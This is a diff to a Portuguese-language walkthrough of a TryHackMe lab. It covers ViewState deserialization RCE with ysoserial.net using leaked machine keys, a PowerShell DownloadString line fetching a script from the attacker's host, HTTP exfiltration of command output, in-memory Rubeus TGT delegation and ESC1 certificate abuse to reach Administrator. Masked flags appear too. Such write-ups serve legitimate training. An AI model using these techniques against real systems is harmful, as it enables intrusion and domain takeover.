@@ -13,7 +13,7 @@ curl -s 'http://<IP>/legacy/RequestStatus.aspx?debug=true'
 curl -s 'http://<IP>/legacy/RequestStatus.aspx?id=1'
 ```
 
-## 2. ViewState e acesso inicial
+## Pergunta 1 - What is the user flag?
 
 Com as duas chaves expostas, gere um ViewState autenticado e criptografado para a página `/legacy/RequestStatus.aspx`. O [ysoserial.net](https://github.com/pwntester/ysoserial.net) oferece o gadget `TextFormattingRunProperties`. Informe o caminho da página, a raiz da aplicação, `SHA1`, `AES` e as chaves observadas. Inclua `--isencrypted`: o formulário usa ViewState criptografado. Use primeiro um comando que faça uma requisição HTTP à sua máquina, para verificar a execução antes de buscar uma sessão ou os arquivos. A geração desse gadget requer o .NET Framework no Windows; o Mono na Kali pode falhar por ausência das bibliotecas WPF. Se a Kali estiver no WSL e a VPN rodar no Windows, a máquina alvo não alcança diretamente o endereço NAT do WSL. Nesse caso, receba o callback no IP do adaptador VPN do Windows ou configure um encaminhamento de porta.
 
@@ -35,7 +35,9 @@ $teste = "(New-Object Net.WebClient).DownloadString('http://<IP_DA_VPN>:8080/pro
 
 Envie o resultado como `__VIEWSTATE` em um `POST` para `/legacy/RequestStatus.aspx?id=1`, mantendo `__VIEWSTATEGENERATOR` e os demais campos ocultos retornados no `GET` anterior. A resposta pode ser HTTP 500 **mesmo quando a carga executa**; confirme pelo efeito do comando ou pela conexão recebida. Para obter dados sem shell interativo, execute comandos curtos por novos ViewStates e envie a saída por HTTP ao listener. No contexto `svc-iisweb`, encontre e leia a prova de usuário em `C:\Users\Public\user.txt`.
 
-## 3. Enumerar AD CS
+Resposta: `THM{m4c...}`
+
+## Preparação para a pergunta 2 - Enumerar AD CS
 
 Obtenha um TGT da sessão atual com `Rubeus.exe tgtdeleg /nowrap`. O processo IIS não precisa de um shell persistente: um comando PowerShell executado por ViewState pode carregar o Rubeus em memória, capturar a saída e enviá-la por HTTP ao listener. Copie somente o bloco `base64(ticket.kirbi)` da saída, converta-o para `.ccache` na Kali e use-o no Certipy. Inspecione as permissões e extensões dos modelos, em vez de assumir que toda CA é vulnerável.
 
@@ -50,7 +52,7 @@ certipy-ad find -u 'svc-iisweb@rubberstamp.local' -k \
 
 O modelo `PrivClientAuth` permite inscrição a `Domain Users`, autenticação de cliente e fornecimento do nome do sujeito pelo solicitante, sem aprovação ou assinatura adicional. Essa combinação caracteriza ESC1. Consulte também o `objectSid` da conta que será impersonada. Um pedido com apenas o UPN pode ser emitido, mas o KDC rejeita a autenticação sem o vínculo de SID neste laboratório.
 
-## 4. Certificado e prova final
+## Pergunta 2 - What is the root flag?
 
 Solicite um certificado com UPN e SID de `Administrator` usando o modelo vulnerável. Autentique-se com o PFX e use o hash NT obtido para acessar o host por WinRM ou WMI. Leia a prova em `C:\Users\Administrator\Desktop\root.txt`.
 
@@ -71,12 +73,7 @@ Envie as duas provas na sala, confirme o progresso de 100% e encerre a Lab Machi
 
 [Voltar ao índice](README.md)
 
-## Perguntas e respostas mascaradas
-
-| Tarefa | # | Pergunta | Resposta mascarada |
-| --- | --- | --- | --- |
-| 1 | 1 | What is the user flag? | `THM{m4c...}` |
-| 1 | 2 | What is the root flag? | `THM{3sc...}` |
+Resposta: `THM{3sc...}`
 
 ## Arquivos auxiliares
 
